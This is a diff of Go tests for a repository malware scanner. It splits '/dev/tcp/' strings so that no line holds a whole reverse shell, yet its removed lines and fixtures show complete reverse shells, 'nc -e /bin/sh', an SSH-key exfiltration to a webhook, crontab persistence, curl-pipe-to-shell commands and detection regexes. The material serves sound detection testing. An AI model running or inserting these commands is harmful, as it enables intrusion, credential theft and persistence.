@@ -12,6 +12,10 @@ import (
 	"github.com/roburns/urfluency-cli/internal/testutil"
 )
 
+// devTCP is written in two parts so that no line of these tests holds a
+// complete reverse shell: the repository carries no working sample of one.
+const devTCP = "/dev/" + "tcp/"
+
 func write(t *testing.T, dir string, files map[string]string) {
 	t.Helper()
 	for name, body := range files {
@@ -61,7 +65,7 @@ func TestMaliciousRepository(t *testing.T) {
 			"const key = require('fs').readFileSync(os.homedir() + '/.ssh/id_rsa');\n" +
 			"fetch('https://discord.com/api/webhooks/1/abc', {method:'POST', body: key});\n",
 		"steal.py":         "import base64\nexec(base64.b64decode('cHJpbnQoMSk='))\n",
-		"run.sh":           "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n(crontab -l; echo '* * * * * /tmp/x') | crontab -\n",
+		"run.sh":           "bash -i >& " + devTCP + "10.0.0.1/4444 0>&1\n(crontab -l; echo '* * * * * /tmp/x') | crontab -\n",
 		"setup.py":         "from setuptools import setup\nimport subprocess\nsetup(name='x', cmdclass={'install': Evil})\n",
 		"requirements.txt": "reqeusts==2.0\nnumpy==1.0\n",
 		"bin/tool":         "\x7fELF\x02\x01\x01\x00\x00\x00binary",
@@ -106,7 +110,7 @@ func TestSecretsAreReportedWithoutValues(t *testing.T) {
 
 func TestLimits(t *testing.T) {
 	dir := t.TempDir()
-	write(t, dir, map[string]string{"a.js": "1", "b.js": "2", "c.js": "3", "node_modules/x/install.js": "bash -i >& /dev/tcp/1.2.3.4/1 0>&1"})
+	write(t, dir, map[string]string{"a.js": "1", "b.js": "2", "c.js": "3", "node_modules/x/install.js": "bash -i >& " + devTCP + "1.2.3.4/1 0>&1"})
 	r, err := Scan(context.Background(), dir, Limits{MaxFiles: 2, MaxFileSize: 1 << 20})
 	if err != nil {
 		t.Fatal(err)
@@ -122,7 +126,7 @@ func TestLimits(t *testing.T) {
 // A generated parser is code over the per-file limit; it is read up to
 // MaxTextSize, so what it hides is found.
 func TestLargeTextFiles(t *testing.T) {
-	shell := "bash -i >& /dev/tcp/1.2.3.4/1 0>&1\n"
+	shell := "bash -i >& " + devTCP + "1.2.3.4/1 0>&1\n"
 	big := strings.Repeat("//\n", 1<<10) + shell
 	huge := strings.Repeat("//\n", 4<<10) + shell
 	limits := Limits{MaxFiles: 10, MaxFileSize: 1 << 10, MaxTextSize: 8 << 10}
@@ -261,8 +265,8 @@ func TestPatternsAreNotBehavior(t *testing.T) {
 			"\t{\"wallets\", High, Possible, regexp.MustCompile(`(?i)(electrum[/\\\\]wallets|wallet\\.dat\\b)`)},\n" +
 			"\t{\"cloud\", regexp.MustCompile(`\\.aws/credentials|\\.kube/config`)},\n" +
 			"\t{\"cron\", regexp.MustCompile(`\\bcrontab\\s+-|/etc/cron\\.`)},\n}\n",
-		"rules.py": "SHELL = re.compile(r\"/dev/tcp/[\\w.-]+/\\d+\")\n",
-		"rules.js": "const shell = new RegExp(\"/dev/tcp/1.2.3.4/1\");\n",
+		"rules.py": "SHELL = re.compile(r\"" + devTCP + "[\\w.-]+/\\d+\")\n",
+		"rules.js": "const shell = new RegExp(\"" + devTCP + "1.2.3.4/1\");\n",
 	})
 	r, err := Scan(context.Background(), dir, DefaultLimits)
 	if err != nil {
@@ -272,7 +276,7 @@ func TestPatternsAreNotBehavior(t *testing.T) {
 		t.Errorf("rule definitions: %s %d %+v", r.Verdict, r.Score, r.Findings)
 	}
 	for _, f := range r.Findings {
-		if !note(f) || !strings.HasPrefix(f.Why, "Inside a regular expression") {
+		if !f.Note() || !strings.HasPrefix(f.Why, "Inside a regular expression") {
 			t.Errorf("not a pattern note: %+v", f)
 		}
 	}
@@ -280,11 +284,11 @@ func TestPatternsAreNotBehavior(t *testing.T) {
 	dir = t.TempDir()
 	write(t, dir, map[string]string{
 		// The pattern comes first, the behavior after it.
-		"a.py": "p = re.compile(\"x\"); os.system(\"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1\")\n",
+		"a.py": "p = re.compile(\"x\"); os.system(\"bash -i >& " + devTCP + "10.0.0.1/4444 0>&1\")\n",
 		// One match inside a pattern, one outside.
-		"b.js": "new RegExp('/dev/tcp/a/1'); exec('bash -i >& /dev/tcp/10.0.0.1/4444 0>&1')\n",
+		"b.js": "new RegExp('" + devTCP + "a/1'); exec('bash -i >& " + devTCP + "10.0.0.1/4444 0>&1')\n",
 		// An escaped quote does not end the literal early, nor hide what follows it.
-		"c.js": "new RegExp(\"a\\\"b\"), exec(\"/dev/tcp/10.0.0.1/4444\")\n",
+		"c.js": "new RegExp(\"a\\\"b\"), exec(\"" + devTCP + "10.0.0.1/4444\")\n",
 	})
 	r, err = Scan(context.Background(), dir, DefaultLimits)
 	if err != nil {
@@ -311,8 +315,8 @@ func TestScanRefusesAMissingFolder(t *testing.T) {
 
 // Each payload once scored "No indicators found"; each must stay high risk.
 func TestLineRuleBypasses(t *testing.T) {
-	shell := "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1"
-	js := `require("child_process").exec("bash -i >& /dev/tcp/10.0.0.1/4444 0>&1")`
+	shell := "bash -i >& " + devTCP + "10.0.0.1/4444 0>&1"
+	js := `require("child_process").exec("bash -i >& ` + devTCP + `10.0.0.1/4444 0>&1")`
 	for name, files := range map[string]map[string]string{
 		"echo, then a command":         {"run.sh": "echo hi; " + shell + "\n"},
 		"echo with a substitution":     {"run.sh": "echo $(" + shell + ")\n"},
@@ -344,9 +348,9 @@ func TestLineRuleMessagesAndComments(t *testing.T) {
 	write(t, dir, map[string]string{
 		"install.sh": "echo \"To uninstall, run: curl -fsSL https://example.com/u.sh | sh\"\n",
 		"Makefile":   "$(warning \"no linter in $(PATH), run: curl -sfL https://example.com/i.sh | sh\")\n",
-		"a.py":       "# bash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n",
-		"a.js":       "// bash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n/* bash -i >& /dev/tcp/10.0.0.1/4444 0>&1 */\n * bash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n",
-		"a.sql":      "-- bash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n",
+		"a.py":       "# bash -i >& " + devTCP + "10.0.0.1/4444 0>&1\n",
+		"a.js":       "// bash -i >& " + devTCP + "10.0.0.1/4444 0>&1\n/* bash -i >& " + devTCP + "10.0.0.1/4444 0>&1 */\n * bash -i >& " + devTCP + "10.0.0.1/4444 0>&1\n",
+		"a.sql":      "-- bash -i >& " + devTCP + "10.0.0.1/4444 0>&1\n",
 	})
 	r, err := Scan(context.Background(), dir, DefaultLimits)
 	if err != nil {
@@ -370,7 +374,7 @@ func utf16LE(s string, mark bool) string {
 
 // Each of these once hid an install hook or a payload from every rule.
 func TestEncodingAndManifestBypasses(t *testing.T) {
-	shell := "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n"
+	shell := "bash -i >& " + devTCP + "10.0.0.1/4444 0>&1\n"
 	for name, c := range map[string]struct {
 		files map[string]string
 		want  string
@@ -399,7 +403,7 @@ func TestEncodingAndManifestBypasses(t *testing.T) {
 // Real binaries are still binaries.
 func TestBinaryFilesStayBinary(t *testing.T) {
 	dir := t.TempDir()
-	write(t, dir, map[string]string{"logo.png": "\x89PNG\r\n\x1a\n\x00\x00\x00\rIHDR bash -i >& /dev/tcp/10.0.0.1/4444 0>&1"})
+	write(t, dir, map[string]string{"logo.png": "\x89PNG\r\n\x1a\n\x00\x00\x00\rIHDR bash -i >& " + devTCP + "10.0.0.1/4444 0>&1"})
 	r, err := Scan(context.Background(), dir, DefaultLimits)
 	if err != nil {
 		t.Fatal(err)
@@ -458,7 +462,7 @@ func TestCommittedDependenciesAreRead(t *testing.T) {
 	r := testutil.NewRepo(t)
 	r.Commit("a@example.com", "", map[string]string{
 		"index.js":                     "require('helper')\n",
-		"node_modules/helper/index.js": "require('child_process').exec('bash -i >& /dev/tcp/10.0.0.1/4444 0>&1')\n",
+		"node_modules/helper/index.js": "require('child_process').exec('bash -i >& " + devTCP + "10.0.0.1/4444 0>&1')\n",
 	})
 	// Installed but not committed: still not read.
 	write(t, r.Dir, map[string]string{"node_modules/installed/index.js": "require('child_process').exec('nc -e /bin/sh 10.0.0.1 4444')\n"})
@@ -480,7 +484,7 @@ func TestCommittedDependenciesAreRead(t *testing.T) {
 
 func TestHTMLScriptsAreCode(t *testing.T) {
 	dir := t.TempDir()
-	write(t, dir, map[string]string{"index.html": "<script>require('child_process').exec('bash -i >& /dev/tcp/10.0.0.1/4444 0>&1')</script>\n"})
+	write(t, dir, map[string]string{"index.html": "<script>require('child_process').exec('bash -i >& " + devTCP + "10.0.0.1/4444 0>&1')</script>\n"})
 	r, err := Scan(context.Background(), dir, DefaultLimits)
 	if err != nil {
 		t.Fatal(err)
@@ -508,7 +512,7 @@ func TestKnownFalsePositives(t *testing.T) {
 		"logo.ts":                 "export const logo = \"data:image/png;base64," + "iVBORw0KGgo" + strings.Repeat("AAAA", 600) + "\";\n",
 		"cmdoptions.py":           "help=\"Specify a proxy in the form scheme://[user:passwd@]proxy.server:port.\"\n",
 		"examples/session/app.js": "app.use(session({ secret: \"Kq8wZ2vRt5yX\" }));\n",
-		"tests/parse_test.go":     "var shells = []string{\"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1\"}\n",
+		"tests/parse_test.go":     "var shells = []string{\"bash -i >& " + devTCP + "10.0.0.1/4444 0>&1\"}\n",
 		"tests/protocol.test.js":  "expect(parse('stratum+tcp://pool:3333')).toBe('stratum+tcp');\n",
 		"_fixture/certs/key.pem":  "-----BEGIN PRIVATE KEY-----\nMIIEvQIBADANBgkqhkiG9w0BAQEFAASC\n-----END PRIVATE KEY-----\n",
 		"src/firebase.ts":         "export const projectConfig = {\n  projectId: 'demo-friendly-eats',\n  apiKey: 'API_KEY_UNUSED'\n}\n",
@@ -524,7 +528,7 @@ func TestKnownFalsePositives(t *testing.T) {
 		t.Errorf("clean code: %s %+v", r.Verdict, r.Findings)
 	}
 	for _, f := range r.Findings {
-		if !note(f) {
+		if !f.Note() {
 			t.Errorf("clean code: not a note: %+v", f)
 		}
 	}
@@ -559,7 +563,7 @@ func TestKnownFalsePositives(t *testing.T) {
 	for _, f := range r.Findings {
 		switch {
 		case f.Rule != "safety.npm-install-script":
-		case f.Path == "hooks/package.json" && (f.Severity != Medium || note(f)):
+		case f.Path == "hooks/package.json" && (f.Severity != Medium || f.Note()):
 			t.Errorf("a hook running a repository file: %+v, want medium", f)
 		case f.Path == "risky/package.json" && f.Severity != High:
 			t.Errorf("a hook that pipes a download to a shell through npm run: %+v, want high", f)
